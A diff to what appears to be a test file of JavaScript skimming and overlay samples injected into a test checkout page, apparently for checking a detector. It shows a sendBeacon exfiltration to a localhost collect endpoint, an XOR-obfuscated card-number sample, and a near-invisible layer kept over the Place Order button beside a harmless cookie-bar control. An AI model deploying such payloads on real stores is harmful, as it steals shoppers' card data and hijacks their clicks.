@@ -1062,6 +1062,45 @@ SKIMS = {
     navigator.sendBeacon('http://localhost:PORT/collect?k=beacon', new Blob([data], {type: 'text/plain'}));
   });
 })();""",
+    # a store's own cookie bar: fixed to the bottom 40% of the viewport, over Place Order where the
+    # page happens to put it (a spacer keeps the button's centre at 85% of the viewport's height,
+    # with room below it to scroll). Harmless: centred, the button is clear of it.
+    "cookiebar": """(() => {
+  const button = document.getElementById('place_order');
+  const spacer = document.createElement('div');
+  button.parentNode.insertBefore(spacer, button);
+  const tail = document.createElement('div');
+  tail.style.height = '2000px';
+  document.body.appendChild(tail);
+  const bar = document.createElement('div');
+  bar.id = 'cookie-bar';
+  bar.textContent = 'We use cookies.';
+  bar.style.cssText = 'position:fixed;left:0;right:0;bottom:0;height:40vh;z-index:99999;background:#eee';
+  document.body.appendChild(bar);
+  const place = () => {  // the button's centre at 85% of the viewport's height, the page at the top
+    const r = button.getBoundingClientRect();
+    const want = innerHeight * 0.85 - (r.top + scrollY + r.height / 2);
+    spacer.style.height = Math.max(0, (parseFloat(spacer.style.height) || 0) + want) + 'px';
+  };
+  place();
+  document.addEventListener('change', () => setTimeout(place, 0));
+})();""",
+    # a fixed layer that follows Place Order wherever it is scrolled: it never lets go
+    "fixedcover": """(() => {
+  const button = document.getElementById('place_order');
+  const layer = document.createElement('div');
+  layer.id = 'fx-fixed';
+  document.body.appendChild(layer);
+  const place = () => {
+    const r = button.getBoundingClientRect();
+    layer.style.cssText = 'position:fixed;z-index:99999;background:rgba(0,0,0,0.01);left:' + r.left + 'px;top:'
+      + r.top + 'px;width:' + r.width + 'px;height:' + r.height + 'px';
+  };
+  place();
+  document.addEventListener('scroll', place, true);
+  document.addEventListener('change', () => setTimeout(place, 0));
+  setInterval(place, 50);
+})();""",
     # XORs the number before sending it: no match in the request, only the read
     "xor": """(() => {
   const n = document.getElementById('testcard-card-number');
